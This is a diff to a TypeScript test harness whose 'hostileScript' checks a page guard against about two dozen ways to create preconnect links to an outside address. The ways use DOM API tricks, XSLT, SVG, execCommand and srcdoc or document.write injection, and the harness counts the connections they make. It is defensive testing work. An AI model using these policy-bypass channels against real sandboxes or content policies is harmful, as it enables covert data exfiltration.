@@ -6,8 +6,8 @@
 export interface Outside {
   /** An address that answers anything, on another origin. */
   readonly http: string;
-  /** A port that only counts connections. */
-  readonly tcp: string;
+  /** For each of `LINKS`, a port that only counts connections. */
+  readonly tcp: Readonly<Record<string, string>>;
   /** A STUN address, `host:port`. */
   readonly stun: string;
   /** The hash of a script the policy allows, as an `integrity` value. */
@@ -59,6 +59,37 @@ export const MOVES = [
   "datapage",
   "blobpage",
 ] as const;
+
+/**
+ * Ways to write a link that prepares a connection. `u` is its address. No policy stops the
+ * connection in WebKit, so the guard has to take each of them away.
+ */
+export const LINKS = {
+  property: `const l=document.createElement("link");l.rel="preconnect";l.href=u;document.head.append(l)`,
+  tokens: `const l=document.createElement("link");l.relList.add("preconnect");l.href=u;document.head.append(l)`,
+  attribute: `const l=document.createElement("link");l.setAttribute("REL","preconnect");l.href=u;document.head.append(l)`,
+  secondname: `let i=0;const l=document.createElement("link");l.setAttribute({toString:()=>i++?"x":"rel"},"preconnect");l.href=u;document.head.append(l)`,
+  namespace: `const l=document.createElement("link");l.setAttributeNS(null,"rel","preconnect");l.href=u;document.head.append(l)`,
+  node: `const l=document.createElement("link"),a=document.createAttribute("rel");a.value="preconnect";l.setAttributeNode(a);l.href=u;document.head.append(l)`,
+  named: `const l=document.createElement("link"),a=document.createAttribute("rel");a.value="preconnect";l.attributes.setNamedItem(a);l.href=u;document.head.append(l)`,
+  toggle: `const l=document.createElement("link");l.toggleAttribute("rel");l.attributes[0].value="preconnect";l.href=u;document.head.append(l)`,
+  markup: `const d=document.body.appendChild(document.createElement("div"));d.innerHTML=html`,
+  outer: `const d=document.body.appendChild(document.createElement("div"));d.outerHTML=html`,
+  adjacent: `document.body.insertAdjacentHTML("beforeend",html)`,
+  shadow: `const d=document.body.appendChild(document.createElement("div"));d.attachShadow({mode:"open"}).innerHTML=html`,
+  unsafe: `const d=document.body.appendChild(document.createElement("div"));d.setHTMLUnsafe(html)`,
+  range: `document.head.append(document.createRange().createContextualFragment(html))`,
+  parser: `document.head.append(new DOMParser().parseFromString(html,"text/html").querySelector("link"))`,
+  parsed: `document.head.append(Document.parseHTMLUnsafe(html).querySelector("link"))`,
+  sheet: `const X="http://www.w3.org/1999/XSL/Transform",d=document.implementation.createDocument(X,"x:stylesheet");d.documentElement.setAttribute("version","1.0");const e=(p,n,a)=>{const c=p.appendChild(d.createElementNS(X,"x:"+n));for(const k in a)c.setAttribute(k,a[k]);return c};e(d.documentElement,"output",{method:"html"});const l=e(e(d.documentElement,"template",{match:"/"}),"element",{name:"link"});e(l,"attribute",{name:"rel"}).append("preconnect");e(l,"attribute",{name:"href"}).append(u);const p=new XSLTProcessor();p.importStylesheet(d);document.head.append(p.transformToFragment(document.implementation.createDocument("","a"),document))`,
+  inner: `const f=document.createElement("iframe");f.srcdoc=html;document.body.append(f)`,
+  innerattribute: `const f=document.createElement("iframe");f.setAttribute("srcdoc",html);document.body.append(f)`,
+  picture: `new Image().src="data:image/svg+xml,"+encodeURIComponent('<svg xmlns="http://www.w3.org/2000/svg"><foreignObject width="9" height="9"><link xmlns="http://www.w3.org/1999/xhtml" rel="preconnect" href="'+u+'"/></foreignObject></svg>')`,
+  sanitised: `const d=document.body.appendChild(document.createElement("div"));d.setHTML(html,{sanitizer:{elements:["link"],attributes:["rel","href"]}})`,
+  command: `const d=document.body.appendChild(document.createElement("div"));d.contentEditable="true";d.append("x");getSelection().selectAllChildren(d);document.execCommand("insertHTML",false,html)`,
+  written: `document.write(html)`,
+  header: `document.head.append(Object.assign(document.createElement("meta"),{httpEquiv:"Link",content:"<"+u+">; rel=preconnect"}))`,
+} as const;
 
 export const hostileScript = ({ http, tcp, stun, allowed }: Outside) => `
 const OPERATION = "${OPERATION}";
@@ -112,7 +143,13 @@ const requests = {
 const click = (set) => put("a", { textContent: "x", ...set }).click();
 const attacks = {
   requests: async () => { for (const run of Object.values(requests)) await attempt(run); await wait(600); },
-  preconnect: () => put("link", { rel: "preconnect", href: "${tcp}" }, document.head),
+  links: async () => {
+    const ways = {${Object.entries(LINKS)
+      .map(([name, code]) => `${name}: (u, html) => { ${code} }`)
+      .join(",")}};
+    for (const [name, u] of Object.entries(${JSON.stringify(tcp)})) await attempt(() => ways[name](u, '<link rel="preconnect" href="' + u + '">'));
+    await wait(600);
+  },
   form: () => put("form", { action: at("form"), method: "post" }).submit(),
   self: () => { location.href = at("self"); },
   refresh: () => put("meta", { httpEquiv: "refresh", content: "0;url=" + at("refresh") }, document.head),
@@ -139,7 +176,7 @@ const attacks = {
   },
   nestedrealm: async () => {
     const seen = [];
-    for (const set of [{}, { src: "about:blank" }, { srcdoc: "<p>x" }, { src: "javascript:1" }]) {
+    for (const set of [{}, { src: "about:blank" }, { src: "javascript:1" }]) {
       const inner = put("iframe", set);
       seen.push(await attempt(() => { rtc(inner.contentWindow.RTCPeerConnection); return "a connection"; }));
       await wait(100);
@@ -150,12 +187,19 @@ const attacks = {
   },
   // A document inside this one, with this same script, which the policy lets in by its hash.
   nestedself: async () => {
-    put("iframe", { srcdoc: "<a id=weft></a><script>" + document.scripts[1].textContent + "</" + "script>" });
+    const html = "<script>" + document.scripts[1].textContent + "</" + "script>";
+    for (const fill of [(f) => { f.srcdoc = html; }, (f) => f.setAttribute("srcdoc", html), (f) => f.setAttribute("SrcDoc", html)]) {
+      const inner = document.createElement("iframe");
+      await attempt(() => fill(inner));
+      document.body.append(inner);
+    }
     await wait(500);
   },
   reopened: async () => {
     document.open();
-    document.write("<body><p>new</p><script>window.fresh = 1</" + "script></body>");
+    await attempt(() => document.write("<body><script>window.fresh = 1</" + "script></body>"));
+    const root = document.documentElement ?? document.appendChild(document.createElement("html"));
+    put("script", { textContent: "window.fresh = 1" }, root);
     // Not closed: an end would be a second load, and the page around it would close the screen.
     await wait(100);
     const seen = present(window);
